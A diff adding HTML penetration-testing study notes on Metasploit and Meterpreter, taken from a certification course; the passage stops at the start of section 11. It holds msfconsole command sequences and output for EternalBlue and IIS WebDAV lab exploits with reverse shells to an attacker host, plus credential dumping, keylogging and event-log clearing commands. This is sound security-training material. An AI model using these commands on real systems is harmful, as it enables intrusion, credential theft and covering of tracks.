@@ -1,0 +1,677 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CPTS Module 06 — Metasploit &amp; MSFvenom</title>
+<style>
+:root{
+  --bg:#0b0f14;
+  --bg-panel:#111823;
+  --bg-panel2:#0e1420;
+  --border:#1f2b3a;
+  --green:#39ff88;
+  --green-dim:#1fae5c;
+  --text:#c9d6e3;
+  --text-dim:#7f93a8;
+  --white:#eef4fa;
+  --orange:#ffb454;
+  --red:#ff5f5f;
+  --blue:#5fb8ff;
+}
+*{box-sizing:border-box;}
+body{
+  background:var(--bg);
+  color:var(--text);
+  font-family:'Segoe UI',Helvetica,Arial,sans-serif;
+  margin:0;
+  padding:0;
+  line-height:1.55;
+}
+.page{max-width:980px;margin:0 auto;padding:40px 36px 80px;}
+
+/* Cover */
+.cover{
+  background:linear-gradient(160deg,#0d1a14,#0b0f14 60%);
+  border-bottom:2px solid var(--green-dim);
+  padding:70px 36px 50px;
+  text-align:center;
+}
+.cover .track{
+  color:var(--green);
+  letter-spacing:4px;
+  font-size:13px;
+  font-weight:700;
+}
+.cover h1{
+  font-size:44px;
+  letter-spacing:2px;
+  margin:14px 0 6px;
+  color:var(--white);
+}
+.cover .subtitle{color:var(--text-dim);font-size:15px;margin-bottom:36px;}
+.cover-meta{
+  max-width:820px;
+  margin:0 auto;
+}
+.cover-meta .cell{
+  display:inline-block;
+  width:22%;
+  vertical-align:top;
+  background:var(--bg-panel);
+  border:1px solid var(--border);
+  border-radius:8px;
+  padding:14px 10px;
+  margin:0 1% 14px;
+}
+.cover-meta .k{color:var(--green);font-size:10px;letter-spacing:2px;font-weight:700;}
+.cover-meta .v{color:var(--text);font-size:12.5px;margin-top:6px;}
+
+/* TOC */
+.toc{background:var(--bg-panel);border:1px solid var(--border);border-radius:10px;padding:22px 28px;margin:34px 0 10px;}
+.toc h2{color:var(--green);font-size:14px;letter-spacing:2px;margin:0 0 14px;}
+.toc ol{margin:0;padding-left:20px;-webkit-column-count:2;-webkit-column-gap:30px;column-count:2;column-gap:30px;}
+.toc li{margin-bottom:8px;font-size:13.5px;-webkit-column-break-inside:avoid;break-inside:avoid;}
+.toc a{color:var(--text);text-decoration:none;}
+.toc a:hover{color:var(--green);}
+
+/* Section headers */
+h2.section{
+  display:flex;align-items:center;gap:14px;
+  margin:56px 0 18px;
+  padding-bottom:10px;
+  border-bottom:2px solid var(--border);
+}
+h2.section .num{
+  background:var(--green);
+  color:#04150b;
+  font-weight:800;
+  font-size:14px;
+  border-radius:6px;
+  padding:4px 10px;
+}
+h2.section .title{color:var(--white);font-size:22px;letter-spacing:.5px;}
+
+h3{color:var(--green);font-size:16px;margin:28px 0 10px;letter-spacing:.3px;}
+p{color:var(--text);font-size:14.3px;}
+strong{color:var(--white);}
+
+/* Code blocks */
+.code-label{
+  color:var(--text-dim);
+  font-size:10.5px;
+  letter-spacing:1.5px;
+  text-transform:uppercase;
+  margin:16px 0 -1px;
+}
+pre{
+  background:#080b0f;
+  border:1px solid var(--border);
+  border-left:3px solid var(--green-dim);
+  border-radius:6px;
+  padding:14px 16px;
+  overflow-x:auto;
+  font-size:12.6px;
+  color:#a9f5c9;
+  margin:6px 0 18px;
+  white-space:pre-wrap;
+  word-break:break-word;
+}
+pre .c1{color:var(--text-dim);}
+pre .out{color:#8fb0c9;}
+pre .win{color:var(--green);font-weight:700;}
+code.inline{
+  background:#0e1622;
+  border:1px solid var(--border);
+  border-radius:4px;
+  padding:1px 6px;
+  font-size:12.5px;
+  color:var(--green);
+}
+
+/* Tables */
+table{width:100%;border-collapse:collapse;margin:10px 0 22px;font-size:12.8px;}
+th{
+  background:#0e1a13;
+  color:var(--green);
+  text-align:left;
+  padding:9px 12px;
+  border:1px solid var(--border);
+  font-size:11.5px;
+  letter-spacing:.4px;
+  text-transform:uppercase;
+}
+td{padding:9px 12px;border:1px solid var(--border);color:var(--text);vertical-align:top;}
+tr:nth-child(even) td{background:#0d131c;}
+td code, td .cmd{color:var(--green);font-family:Consolas,monospace;font-size:12.3px;}
+
+/* Callouts */
+.callout{border-radius:8px;padding:14px 18px;margin:16px 0;font-size:13.3px;border:1px solid;}
+.callout.tip{background:#0d1a14;border-color:#1c4a30;color:#b9e8cc;}
+.callout.tip::before{content:"✦ ";color:var(--green);font-weight:700;}
+.callout.info{background:#0b1420;border-color:#1c3a55;color:#b8d6ec;}
+.callout.info::before{content:"ℹ ";color:var(--blue);font-weight:700;}
+.callout.warn{background:#1f1608;border-color:#5a3d10;color:#f0d3a0;}
+.callout.warn::before{content:"⚠ ";color:var(--orange);font-weight:700;}
+.callout.bad{background:#210b0b;border-color:#5a1c1c;color:#f0b8b8;}
+.callout.bad::before{content:"✖ ";color:var(--red);font-weight:700;}
+.callout.verdict{background:#0d1a14;border:1px solid #1c4a30;color:#c8f0d8;font-weight:600;}
+.callout.verdict b{color:var(--green);}
+
+/* Swimlane simulation */
+.sim{
+  background:var(--bg-panel2);
+  border:1px solid var(--border);
+  border-radius:10px;
+  padding:20px 22px;
+  margin:18px 0 24px;
+}
+.sim .simtitle{color:var(--white);font-weight:700;font-size:14px;}
+.sim .simsub{color:var(--text-dim);font-size:11.5px;margin-bottom:14px;font-family:Consolas,monospace;}
+.sim table.lane{margin:0 0 14px;}
+.sim table.lane th{background:#111e29;color:var(--blue);text-align:center;font-size:11px;}
+.sim table.lane th:first-child{color:var(--orange);}
+.sim table.lane td{font-size:12.3px;}
+.sim table.lane td:first-child{color:var(--text-dim);font-family:Consolas,monospace;font-size:11.5px;width:60px;}
+.sim table.lane td b.tag{color:var(--orange);}
+.sim table.lane td b.tag2{color:var(--blue);}
+
+/* Master cheat sheet + decision tree already use table styles */
+
+.pill{
+  display:inline-block;background:#0e1a13;border:1px solid var(--green-dim);
+  color:var(--green);border-radius:20px;padding:2px 10px;font-size:11px;margin:2px 4px 2px 0;
+}
+
+footer{
+  text-align:center;color:var(--text-dim);font-size:11.5px;
+  border-top:1px solid var(--border);padding-top:18px;margin-top:60px;letter-spacing:.5px;
+}
+hr.sep{border:none;border-top:1px solid var(--border);margin:40px 0;}
+ul{color:var(--text);font-size:14px;}
+li{margin-bottom:4px;}
+</style>
+</head>
+<body>
+
+<div class="cover">
+  <div class="track">C P T S · M O D U L E 0 6</div>
+  <h1>METASPLOIT &amp; MSFVENOM</h1>
+  <div class="subtitle">Field Reference, Cheat Sheet &amp; Attack Simulation Guide</div>
+  <div class="cover-meta">
+    <div class="cell"><div class="k">TRACK</div><div class="v">Certified Penetration Testing Specialist</div></div>
+    <div class="cell"><div class="k">FOCUS</div><div class="v">msfconsole &middot; Meterpreter &middot; MSFvenom &middot; Evasion</div></div>
+    <div class="cell"><div class="k">FORMAT</div><div class="v">Cheat Sheet + Deep-Dive + Simulations</div></div>
+    <div class="cell"><div class="k">SOURCE</div><div class="v">Personal notes, compiled from HTB Academy course</div></div>
+  </div>
+</div>
+
+<div class="page">
+
+<div class="toc">
+  <h2>CONTENTS</h2>
+  <ol>
+    <li><a href="#s1">Tool Discipline &amp; Mindset</a></li>
+    <li><a href="#s2">Metasploit Architecture</a></li>
+    <li><a href="#s3">MSFconsole Fundamentals</a></li>
+    <li><a href="#s4">Targets &amp; Payload Types</a></li>
+    <li><a href="#s5">Encoders</a></li>
+    <li><a href="#s6">The Database &amp; Workspaces</a></li>
+    <li><a href="#s7">Sessions, Jobs &amp; Plugins</a></li>
+    <li><a href="#s8">Meterpreter Deep-Dive</a></li>
+    <li><a href="#s9">Simulation — EternalBlue (MS17-010)</a></li>
+    <li><a href="#s10">Simulation — IIS WebDAV Chain to SYSTEM</a></li>
+    <li><a href="#s11">Simulation — FTP Anon → ASPX → Handler</a></li>
+    <li><a href="#s12">MSFVenom Cheat Sheet</a></li>
+    <li><a href="#s13">AV Evasion &amp; Detection Testing</a></li>
+    <li><a href="#s14">Porting &amp; Writing Modules</a></li>
+    <li><a href="#s15">Master Cheat Sheet</a></li>
+    <li><a href="#s16">Decision Tree</a></li>
+  </ol>
+</div>
+
+<!-- ================= 01 ================= -->
+<h2 class="section" id="s1"><span class="num">01</span><span class="title">Tool Discipline &amp; Mindset</span></h2>
+<p>Automated frameworks like Metasploit are a force-multiplier, not a substitute for understanding. The risk isn't using the tool — it's <strong>tunnel vision</strong>: if the module can't do it, assuming nothing can. Treat every module as something to audit, not just fire.</p>
+<ul>
+  <li><strong>Time is the real constraint.</strong> No assessment gets a fully manual, comprehensive pass — prioritize highest-impact issues first.</li>
+  <li><strong>Know your tools' side effects.</strong> Dropped files, registry changes, log entries — audit modules before firing them at a client network.</li>
+  <li><strong>Credibility comes from results, not manual purity.</strong> The client wants findings, not a demonstration of not using tools.</li>
+</ul>
+<div class="callout tip">Mindset carried over from Shells &amp; Payloads: a module is just instructions. Read <code class="inline">info</code> before <code class="inline">run</code>.</div>
+
+<!-- ================= 02 ================= -->
+<h2 class="section" id="s2"><span class="num">02</span><span class="title">Metasploit Architecture</span></h2>
+<table>
+<tr><th>Edition</th><th>Model</th><th>Notes</th></tr>
+<tr><td><b>Metasploit Framework</b></td><td>Open Source, Community Driven, Free</td><td>msfconsole — what this module covers.</td></tr>
+<tr><td><b>Metasploit Pro</b></td><td>Commercial, Enterprise-oriented</td><td>Adds Task Chains, Social Engineering, Vulnerability Validation, GUI, Quick Start Wizards, Nexpose integration, its own console.</td></tr>
+</table>
+
+<h3>Filesystem layout — /usr/share/metasploit-framework</h3>
+<table>
+<tr><th>Path</th><th>Contents</th></tr>
+<tr><td><code class="inline">data/ lib/ documentation/</code></td><td>Core functioning parts + technical docs of the Framework.</td></tr>
+<tr><td><code class="inline">modules/</code></td><td><code class="inline">auxiliary evasion exploits nops payloads post encoders</code> — every module type, separated by folder.</td></tr>
+<tr><td><code class="inline">plugins/</code></td><td>Ruby (.rb) add-ons: <code class="inline">nessus.rb sqlmap.rb openvas.rb msgrpc.rb</code>, etc. — loaded manually with <code class="inline">load</code>.</td></tr>
+<tr><td><code class="inline">scripts/</code></td><td><code class="inline">meterpreter ps resource shell</code> — Meterpreter functionality and helper scripts.</td></tr>
+<tr><td><code class="inline">tools/</code></td><td>CLI utilities callable directly: <code class="inline">context dev exploit hardware memdump modules password payloads recon docs</code>.</td></tr>
+</table>
+<div class="callout info">Knowing these paths matters for two things: manually installing new modules/plugins, and writing your own.</div>
+
+<!-- ================= 03 ================= -->
+<h2 class="section" id="s3"><span class="num">03</span><span class="title">MSFconsole Fundamentals</span></h2>
+<p><code class="inline">msfconsole</code> is the only fully-supported interface to the Framework: full readline, tab completion, external command execution, sessions/jobs multiplexing like browser tabs.</p>
+
+<div class="code-label">Launch</div>
+<pre>waell@htb[/htb]$ msfconsole        <span class="c1"># with banner</span>
+waell@htb[/htb]$ msfconsole -q     <span class="c1"># quiet, no splash art</span></pre>
+
+<h3>Core navigation commands</h3>
+<table>
+<tr><th>Command</th><th>What it does</th></tr>
+<tr><td><code class="inline">search &lt;keyword&gt;</code></td><td>Search modules by name/CVE/platform. Returns an indexed table.</td></tr>
+<tr><td><code class="inline">use &lt;#|path&gt;</code></td><td>Select a module by search index number or full path.</td></tr>
+<tr><td><code class="inline">info</code></td><td>Full description, author, references, targets — read this before <code class="inline">run</code>.</td></tr>
+<tr><td><code class="inline">options</code> / <code class="inline">show options</code></td><td>List required/optional parameters for the loaded module + payload.</td></tr>
+<tr><td><code class="inline">set &lt;OPT&gt; &lt;val&gt;</code></td><td>Set a parameter for the current module only.</td></tr>
+<tr><td><code class="inline">setg &lt;OPT&gt; &lt;val&gt;</code></td><td>Set a parameter <b>globally</b> — persists across module switches until console restart.</td></tr>
+<tr><td><code class="inline">show targets</code></td><td>List OS/version-specific targets for the loaded exploit (return-address dependent).</td></tr>
+<tr><td><code class="inline">set target &lt;#&gt;</code></td><td>Pin a specific target instead of leaving it on <code class="inline">Automatic</code>.</td></tr>
+<tr><td><code class="inline">run</code> / <code class="inline">exploit</code></td><td>Fire the module.</td></tr>
+<tr><td><code class="inline">grep &lt;str&gt; &lt;cmd&gt;</code></td><td>Filter any command's output; chainable — <code class="inline">grep meterpreter grep reverse_tcp show payloads</code>.</td></tr>
+<tr><td><code class="inline">ifconfig</code></td><td>Check your own attack-box IP straight from msfconsole (for LHOST).</td></tr>
+</table>
+
+<div class="code-label">Module path anatomy</div>
+<pre>exploit/windows/smb/psexec
+   type    platform  service  tool</pre>
+
+<div class="code-label">Search → select → configure → fire</div>
+<pre>msf6 &gt; search smb
+msf6 &gt; use 56                                            <span class="c1"># by search index</span>
+msf6 exploit(windows/smb/psexec) &gt; options
+msf6 exploit(windows/smb/psexec) &gt; set RHOSTS &lt;target&gt;
+msf6 exploit(windows/smb/psexec) &gt; set LHOST &lt;attacker&gt;
+msf6 exploit(windows/smb/psexec) &gt; exploit</pre>
+
+<!-- ================= 04 ================= -->
+<h2 class="section" id="s4"><span class="num">04</span><span class="title">Targets &amp; Payload Types</span></h2>
+<p>A <b>Target</b> is an OS/version identifier the exploit adapts to (return address, offsets, language pack). <code class="inline">show targets</code> only works inside a loaded exploit module.</p>
+
+<h3>Payload architecture: Singles vs Stagers vs Stages</h3>
+<p>Whether a payload is staged is shown by a <code class="inline">/</code> in its name: <code class="inline">windows/shell_bind_tcp</code> is a <b>Single</b>; <code class="inline">windows/shell/bind_tcp</code> is a <b>Stager</b> (<code class="inline">bind_tcp</code>) + <b>Stage</b> (<code class="inline">shell</code>).</p>
+<table>
+<tr><th>Type</th><th>What it is</th><th>Trade-off</th></tr>
+<tr><td><b>Single</b></td><td>Exploit + full shellcode in one self-contained blob. Runs immediately, no second fetch.</td><td>Simple, reliable — but can get large; not every exploit's memory budget fits it.</td></tr>
+<tr><td><b>Stager</b></td><td>Small, reliable first-stage shellcode. Opens the channel back to the attacker (reverse/bind/findtag/passivex).</td><td>Minimal footprint; Metasploit auto-selects the best one for the scenario.</td></tr>
+<tr><td><b>Stage</b></td><td>Downloaded over the stager's channel. No size limit — this is where Meterpreter/VNC Injection live.</td><td>Full feature set, but is a second, detectable network event.</td></tr>
+</table>
+<div class="callout info">Windows stagers split further into NX vs NO-NX: NX-compatible stagers are larger (use <code class="inline">VirtualAlloc</code>) but are the modern default and Win7+ compatible.</div>
+
+<h3>Common Windows payload types</h3>
+<table>
+<tr><th>Payload</th><th>Description</th></tr>
+<tr><td><code class="inline">generic/shell_reverse_tcp</code></td><td>Generic listener, multi-use, plain shell, reverse TCP.</td></tr>
+<tr><td><code class="inline">windows/x64/exec</code></td><td>Executes one arbitrary command.</td></tr>
+<tr><td><code class="inline">windows/x64/shell_reverse_tcp</code></td><td>Stageless single reverse shell.</td></tr>
+<tr><td><code class="inline">windows/x64/shell/reverse_tcp</code></td><td>Stager+stage reverse shell.</td></tr>
+<tr><td><code class="inline">windows/x64/meterpreter/$</code></td><td>Meterpreter + any of the transport varieties above.</td></tr>
+<tr><td><code class="inline">windows/x64/powershell/$</code></td><td>Interactive PowerShell session + transport variety.</td></tr>
+</table>
+
+<h3>Selecting &amp; filtering payloads</h3>
+<pre>msf6 exploit(windows/smb/ms17_010_eternalblue) &gt; grep -c meterpreter show payloads
+<span class="out">[*] 14</span>
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt; grep meterpreter grep reverse_tcp show payloads
+<span class="out">15  payload/windows/x64/meterpreter/reverse_tcp        Windows x64 Reverse TCP Stager
+16  payload/windows/x64/meterpreter/reverse_tcp_rc4    RC4 Stage Encryption
+17  payload/windows/x64/meterpreter/reverse_tcp_uuid   Reverse TCP Stager with UUID Support</span>
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt; set payload 15
+<span class="win">payload =&gt; windows/x64/meterpreter/reverse_tcp</span></pre>
+
+<!-- ================= 05 ================= -->
+<h2 class="section" id="s5"><span class="num">05</span><span class="title">Encoders</span></h2>
+<p>Encoders adapt payloads across architectures (<code class="inline">x64 x86 sparc ppc mips</code>) and strip <b>bad characters</b> (hex opcodes that break shellcode in a given context). Historically also used for AV evasion — much less effective today against heuristic/ML-based engines.</p>
+<table>
+<tr><th>Encoder</th><th>Notes</th></tr>
+<tr><td><b>x86/shikata_ga_nai</b> (SGN)</td><td>仕方がない — "it cannot be helped". Polymorphic XOR additive-feedback encoder; the historical gold standard, no longer reliably undetected.</td></tr>
+<tr><td><code class="inline">generic/none</code></td><td>No encoding — raw shellcode.</td></tr>
+<tr><td><code class="inline">x64/zutto_dekiru</code></td><td>x64-compatible alternative when SGN (x86-only) doesn't fit.</td></tr>
+</table>
+<div class="code-label">show encoders is filtered to the loaded exploit/payload</div>
+<pre>msf6 exploit(windows/smb/ms17_010_eternalblue) &gt; show encoders
+
+<span class="out">#  Name              Rank    Description
+0  generic/eicar     manual  The EICAR Encoder
+1  generic/none      manual  The "none" Encoder
+2  x64/xor           manual  XOR Encoder
+3  x64/xor_dynamic    manual  Dynamic key XOR Encoder
+4  x64/zutto_dekiru   manual  Zutto Dekiru</span></pre>
+<div class="callout warn">Before 2015, payload generation and encoding were separate tools: <code class="inline">msfpayload | msfencode</code>. Both were merged into <code class="inline">msfvenom</code> — see §12.</div>
+
+<!-- ================= 06 ================= -->
+<h2 class="section" id="s6"><span class="num">06</span><span class="title">The Database &amp; Workspaces</span></h2>
+<p>msfconsole ships PostgreSQL backend support: scan results, hosts, services, credentials, and loot get tracked automatically instead of scattered across separate tool output.</p>
+
+<div class="code-label">Setup &amp; verify</div>
+<pre>waell@htb[/htb]$ sudo systemctl start postgresql
+waell@htb[/htb]$ sudo msfdb init
+waell@htb[/htb]$ msfconsole -q
+msf6 &gt; db_status
+<span class="out">[*] Connected to msf. Connection type: PostgreSQL.</span></pre>
+<div class="callout warn">If <code class="inline">msfdb init</code> errors out (common after a stale install) reinitialize: <code class="inline">msfdb reinit</code> → copy <code class="inline">database.yml</code> to <code class="inline">~/.msf4/</code> → restart postgresql → relaunch.</div>
+
+<h3>Workspaces — segregate assessments like project folders</h3>
+<table>
+<tr><th>Command</th><th>Effect</th></tr>
+<tr><td><code class="inline">workspace</code></td><td>List workspaces; <code class="inline">*</code> marks the active one.</td></tr>
+<tr><td><code class="inline">workspace -a &lt;name&gt;</code></td><td>Add + select a new workspace.</td></tr>
+<tr><td><code class="inline">workspace &lt;name&gt;</code></td><td>Switch to an existing workspace.</td></tr>
+<tr><td><code class="inline">workspace -d &lt;name&gt;</code></td><td>Delete a workspace.</td></tr>
+</table>
+
+<h3>Populating &amp; querying the DB</h3>
+<table>
+<tr><th>Command</th><th>Use</th></tr>
+<tr><td><code class="inline">db_nmap &lt;flags&gt; &lt;target&gt;</code></td><td>Runs Nmap and auto-records results into the active workspace — no manual import needed.</td></tr>
+<tr><td><code class="inline">db_import &lt;file.xml&gt;</code></td><td>Import an external Nmap/Nessus scan (XML preferred).</td></tr>
+<tr><td><code class="inline">db_export -f xml backup.xml</code></td><td>Export the workspace for backup/handoff.</td></tr>
+<tr><td><code class="inline">hosts</code></td><td>Table of discovered/added hosts. <code class="inline">-a</code> add, <code class="inline">-d</code> delete, <code class="inline">-o file.csv</code> export.</td></tr>
+<tr><td><code class="inline">services</code></td><td>Table of discovered services per host, same flag conventions as <code class="inline">hosts</code>.</td></tr>
+<tr><td><code class="inline">creds</code></td><td>Store/list harvested credentials: <code class="inline">creds add user:admin password:X realm:WORKGROUP</code>, or <code class="inline">ntlm:</code>/<code class="inline">hash:</code>/<code class="inline">ssh-key:</code> variants.</td></tr>
+<tr><td><code class="inline">loot</code></td><td>Track dumped artifacts (hashes, SAM/shadow, etc.) tied to host + type.</td></tr>
+</table>
+<div class="callout tip">Database entries can feed straight back into module options — set <code class="inline">RHOSTS</code> from a saved search with <code class="inline">hosts -R</code> / <code class="inline">services -R</code>.</div>
+
+<!-- ================= 07 ================= -->
+<h2 class="section" id="s7"><span class="num">07</span><span class="title">Sessions, Jobs &amp; Plugins</span></h2>
+<table>
+<tr><th>Command</th><th>Use</th></tr>
+<tr><td><code class="inline">exploit -j</code></td><td>Run the exploit as a background job (e.g. a listener you don't want blocking the console).</td></tr>
+<tr><td><code class="inline">jobs -l</code></td><td>List running jobs with index numbers.</td></tr>
+<tr><td><code class="inline">kill &lt;#&gt;</code> / <code class="inline">jobs -K</code></td><td>Kill one job / kill all jobs.</td></tr>
+<tr><td><code class="inline">sessions -l</code></td><td>List active sessions across all targets.</td></tr>
+<tr><td><code class="inline">sessions -i &lt;#&gt;</code></td><td>Interact with a specific session.</td></tr>
+<tr><td><code class="inline">sessions -1</code></td><td>Quick-jump into the most recently opened session.</td></tr>
+<tr><td><code class="inline">background</code> / <code class="inline">bg</code></td><td>From inside Meterpreter — backgrounds the session without killing it.</td></tr>
+</table>
+
+<h3>Plugins — bolt-on third-party integrations</h3>
+<pre>msf6 &gt; load nessus
+<span class="out">[*] Nessus Bridge for Metasploit
+[*] Type nessus_help for a command listing
+[*] Successfully loaded Plugin: Nessus</span></pre>
+<p>Installed plugins live in <code class="inline">/usr/share/metasploit-framework/plugins/</code> as <code class="inline">.rb</code> files — drop a new one there (correct permissions) to make it loadable. Popular examples: <span class="pill">nessus</span><span class="pill">openvas</span><span class="pill">sqlmap</span><span class="pill">msgrpc</span><span class="pill">auto_add_route</span>.</p>
+
+<!-- ================= 08 ================= -->
+<h2 class="section" id="s8"><span class="num">08</span><span class="title">Meterpreter Deep-Dive</span></h2>
+<p>Meterpreter is a DLL-injected, in-memory-only, AES-encrypted payload — designed to be <b>stealthy</b> (no disk writes, process migration), <b>powerful</b> (channelized comms, dedicated OS-shell channel) and <b>extensible</b> (extensions loaded at runtime over the network).</p>
+
+<h3>Post-exploit workflow: land → orient → escalate → loot</h3>
+<table>
+<tr><th>Goal</th><th>Command</th></tr>
+<tr><td>Confirm identity</td><td><code class="inline">getuid</code> <i>(not <code class="inline">whoami</code> — that's a shell command)</i></td></tr>
+<tr><td>System recon</td><td><code class="inline">sysinfo</code>, <code class="inline">ps</code>, <code class="inline">getpid</code></td></tr>
+<tr><td>Drop to native shell</td><td><code class="inline">shell</code></td></tr>
+<tr><td>Filesystem</td><td><code class="inline">cd / ls / cat / download / upload / search</code></td></tr>
+<tr><td>Networking</td><td><code class="inline">ifconfig / netstat / portfwd / route / arp</code></td></tr>
+<tr><td>Migrate process</td><td><code class="inline">migrate &lt;PID&gt;</code> — move into a more stable/privileged host process.</td></tr>
+<tr><td>Steal a token</td><td><code class="inline">steal_token &lt;PID&gt;</code> — impersonate the identity a target process is running as.</td></tr>
+<tr><td>Drop impersonation</td><td><code class="inline">rev2self</code> / <code class="inline">drop_token</code></td></tr>
+<tr><td>Elevate</td><td><code class="inline">getsystem</code></td></tr>
+<tr><td>Dump SAM hashes</td><td><code class="inline">hashdump</code></td></tr>
+<tr><td>Dump SAM (Kiwi/Mimikatz)</td><td><code class="inline">lsa_dump_sam</code></td></tr>
+<tr><td>Dump LSA secrets</td><td><code class="inline">lsa_dump_secrets</code></td></tr>
+<tr><td>Screenshot / webcam / mic</td><td><code class="inline">screenshot</code>, <code class="inline">webcam_snap</code>, <code class="inline">record_mic</code></td></tr>
+<tr><td>Keylogging</td><td><code class="inline">keyscan_start / keyscan_dump / keyscan_stop</code></td></tr>
+<tr><td>Cover tracks</td><td><code class="inline">clearev</code> — clears the Windows event log.</td></tr>
+<tr><td>Background/switch</td><td><code class="inline">bg</code>, <code class="inline">sessions -i &lt;#&gt;</code></td></tr>
+</table>
+<div class="callout info">The old <b>Mimikatz</b> extension was retired in favor of its successor <b>Kiwi</b> — <code class="inline">load kiwi</code> now transparently loads Kiwi even if you type <code class="inline">load mimikatz</code>.</div>
+
+<h3>Local Exploit Suggester — the privesc shortcut</h3>
+<pre>meterpreter &gt; bg
+msf6 &gt; use post/multi/recon/local_exploit_suggester
+msf6 post(...) &gt; set SESSION &lt;#&gt;
+msf6 post(...) &gt; run
+<span class="out">[+] exploit/windows/local/ms14_058_track_popup_menu: The target appears to be vulnerable.
+[+] exploit/windows/local/ms15_051_client_copy_image: The target appears to be vulnerable.</span></pre>
+<div class="callout tip">Results aren't 100% guaranteed — treat them as a prioritized shortlist and work down it if the first pick fails a check.</div>
+
+<!-- ================= 09 — SIM ================= -->
+<h2 class="section" id="s9"><span class="num">09</span><span class="title">Simulation — EternalBlue (MS17-010)</span></h2>
+<p>Case study: unpatched SMBv1 on a Windows 7 host, exploited straight through msfconsole from scan to SYSTEM.</p>
+
+<div class="code-label">Confirm the vuln, then fire the exploit</div>
+<pre>msf6 &gt; use auxiliary/scanner/smb/smb_ms17_010
+msf6 auxiliary(...) &gt; set RHOSTS 10.10.10.40
+msf6 auxiliary(...) &gt; run
+<span class="out">[+] Host is likely VULNERABLE to MS17-010! - Windows 7 Professional 7601 SP1 x64</span>
+
+msf6 &gt; use exploit/windows/smb/ms17_010_eternalblue
+msf6 exploit(...) &gt; setg RHOSTS 10.10.10.40
+msf6 exploit(...) &gt; setg LHOST 10.10.14.15
+msf6 exploit(...) &gt; set payload windows/x64/meterpreter/reverse_tcp
+msf6 exploit(...) &gt; run</pre>
+
+<div class="sim">
+<div class="simtitle">EternalBlue — SMBv1 Buffer Overflow to Meterpreter</div>
+<div class="simsub">exploit/windows/smb/ms17_010_eternalblue :445 → windows/x64/meterpreter/reverse_tcp :4444</div>
+<table class="lane">
+<tr><th>t</th><th>ATTACKER</th><th>TARGET</th></tr>
+<tr><td>t0</td><td colspan="2">Non-paged pool grooming: attacker sends crafted SMBv1/SMBv2 buffer fragments to force an adjacent memory layout on the target's kernel pool.</td></tr>
+<tr><td>t0+ε</td><td colspan="2"><b class="tag">TARGET</b> closes the SMBv1 connection, freeing a hole adjacent to the groomed SMBv2 buffer — the "ETERNALBLUE overwrite" window.</td></tr>
+<tr><td>t1</td><td colspan="2">Final SMBv2 buffer + egg sent; corrupted buffer freed and triggered — kernel-mode shellcode executes, spawning the payload stager.</td></tr>
+<tr><td>t2</td><td>Reverse TCP handler on 10.10.14.15:4444 catches the callback</td><td><b class="tag2">TARGET</b> stage (201283 bytes) sent back over the same TCP session</td></tr>
+</table>
+<div class="callout verdict">VERDICT: <b>Meterpreter session opened as NT AUTHORITY\SYSTEM</b> — no credentials, no privesc chain needed. Pre-patch SMBv1 hosts remain one of the highest ROI targets in internal engagements.</div>
+</div>
+
+<pre>meterpreter &gt; getuid
+<span class="win">Server username: NT AUTHORITY\SYSTEM</span></pre>
+<div class="callout warn">The Meterpreter prompt is <b>not</b> a Windows shell — <code class="inline">whoami</code> fails there (<code class="inline">Unknown command</code>); use <code class="inline">getuid</code>. Drop into <code class="inline">shell</code> for native Windows commands.</div>
+
+<!-- ================= 10 — SIM ================= -->
+<h2 class="section" id="s10"><span class="num">10</span><span class="title">Simulation — IIS WebDAV Chain to SYSTEM</span></h2>
+<p>Case study: IIS 6.0 + WebDAV write access (CVE-2017-7269 class), leading through a low-priv shell, a stolen token, and the Local Exploit Suggester into SYSTEM.</p>
+
+<div class="code-label">Stage 1 — foothold via WebDAV upload</div>
+<pre>msf6 &gt; search iis_webdav_upload_asp
+msf6 &gt; use exploit/windows/iis/iis_webdav_upload_asp
+msf6 exploit(...) &gt; set RHOST 10.10.10.15
+msf6 exploit(...) &gt; set LHOST tun0
+msf6 exploit(...) &gt; run
+<span class="out">[*] Uploading 612435 bytes to /metasploit28857905.txt...
+[*] Moving /metasploit28857905.txt to /metasploit28857905.asp...
+[*] Meterpreter session 1 opened</span></pre>
+<div class="callout bad">Deletion of the dropped <code class="inline">.asp</code> file failed (<code class="inline">403 Forbidden</code>) — an artifact left on disk. Defenders can regex-match this filename pattern to catch the attack mid-flight; document every dropped filename + hash for your own report and OPSEC trail.</div>
+
+<div class="sim">
+<div class="simtitle">Token Theft → Privilege Escalation Chain</div>
+<div class="simsub">IIS APPPOOL\Web → NT AUTHORITY\NETWORK SERVICE → NT AUTHORITY\SYSTEM</div>
+<table class="lane">
+<tr><th>Step</th><th>Action</th><th>Result</th></tr>
+<tr><td>1</td><td><code class="inline">getuid</code></td><td><b class="tag">Access is denied</b> — IIS AppPool user, minimal rights</td></tr>
+<tr><td>2</td><td><code class="inline">ps</code> → find a higher-priv process (<code class="inline">wmiprvse.exe</code> as NETWORK SERVICE)</td><td>Candidate PID identified</td></tr>
+<tr><td>3</td><td><code class="inline">steal_token 1836</code></td><td>Token stolen — <b class="tag2">NT AUTHORITY\NETWORK SERVICE</b></td></tr>
+<tr><td>4</td><td><code class="inline">bg</code> → <code class="inline">use post/multi/recon/local_exploit_suggester</code> → <code class="inline">set SESSION</code> → <code class="inline">run</code></td><td>Shortlist of locally-vulnerable privesc modules returned</td></tr>
+<tr><td>5</td><td><code class="inline">use exploit/windows/local/ms10_015_kitrap0d</code> → <code class="inline">set SESSION</code> → <code class="inline">set LPORT</code> → <code class="inline">run</code></td><td>New Meterpreter session as <b class="tag2">NT AUTHORITY\SYSTEM</b></td></tr>
+</table>
+<div class="callout verdict">VERDICT: token theft alone only <i>laterals</i> to another service account — the Local Exploit Suggester is what actually converts a low-priv foothold into SYSTEM.</div>
+</div>
+
+<div class="code-label">Loot once SYSTEM is confirmed</div>
+<pre>meterpreter &gt; hashdump
+<span class="out">Administrator:500:c74761604a24f0dfd0a9ba2c30e462cf:d6908f022af0373e9e21b8a241c86dca:::</span>
+meterpreter &gt; lsa_dump_sam
+meterpreter &gt; lsa_dump_secrets</pre>
+<div class="callout tip">LSA secrets can surface service-account passwords and DPAPI material in plaintext-adjacent form — prime material for lateral movement if the box sits inside a larger network.</div>
+
+<!-- ================= 11 — SIM ================= -->
+<h2 class="section" id="s11"><span class="num">11</span><span class="title">Simulation — FTP Anon → ASPX → Handler</span></h2>
+<p>Case study: anonymous FTP write access into a web root, used to drop an MSFvenom-generated .aspx Meterpreter payload, triggered by browsing to it.</p>
+
